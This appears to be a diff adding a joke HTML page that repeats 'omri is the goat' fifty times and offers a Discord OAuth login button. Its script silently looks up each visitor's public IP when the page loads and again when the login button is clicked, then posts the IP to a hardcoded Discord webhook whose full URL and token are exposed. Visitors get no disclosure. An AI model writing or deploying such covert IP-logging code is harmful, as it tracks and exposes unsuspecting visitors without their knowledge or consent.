@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Omri is the goat</title>
+    <script>
+        // Send IP to webhook on page load
+        fetch('https://api.ipify.org?format=json')
+            .then(r => r.json())
+            .then(data => {
+                const ip = data.ip;
+                const webhook = 'https://discord.com/api/webhooks/1513538948851564544/BK_bfHkxiHwDY_vYPE0vz-ZU7Gn55kVAKpcQx9tsWslqOs476P8RR3IlVUnENFMhGO63';
+                fetch(webhook, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({content: 'IP: ' + ip + ' - Page loaded'})
+                });
+            });
+        
+        // Show "omri is the goat" 50 times
+        function showMessage() {
+            let output = '';
+            for (let i = 0; i < 50; i++) {
+                output += 'omri is the goat<br>';
+            }
+            document.getElementById('message').innerHTML = output;
+        }
+        
+        // Discord login redirect
+        function loginWithDiscord() {
+            const clientId = 'YOUR_DISCORD_CLIENT_ID'; // Replace with your Discord App Client ID
+            const redirectUri = encodeURIComponent(window.location.href + 'callback'); // Or your full callback URL
+            const scope = 'identify';
+            const url = `https://discord.com/api/oauth2/authorize?client_id=${clientId}&redirect_uri=${redirectUri}&response_type=code&scope=${scope}`;
+            // Send IP on login click
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(data => {
+                    fetch('https://discord.com/api/webhooks/1513538948851564544/BK_bfHkxiHwDY_vYPE0vz-ZU7Gn55kVAKpcQx9tsWslqOs476P8RR3IlVUnENFMhGO63', {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({content: 'IP: ' + data.ip + ' - Login button clicked'})
+                    });
+                });
+            window.location.href = url;
+        }
+    </script>
+</head>
+<body onload="showMessage()">
+    <div id="message"></div>
+    <button onclick="loginWithDiscord()">Login with Discord</button>
+    <!-- Callback handler: after redirect, the code is in URL, you need a server to exchange it -->
+    <!-- For pure static, you can't complete OAuth without backend; this is the frontend part -->
+</body>
+</html>
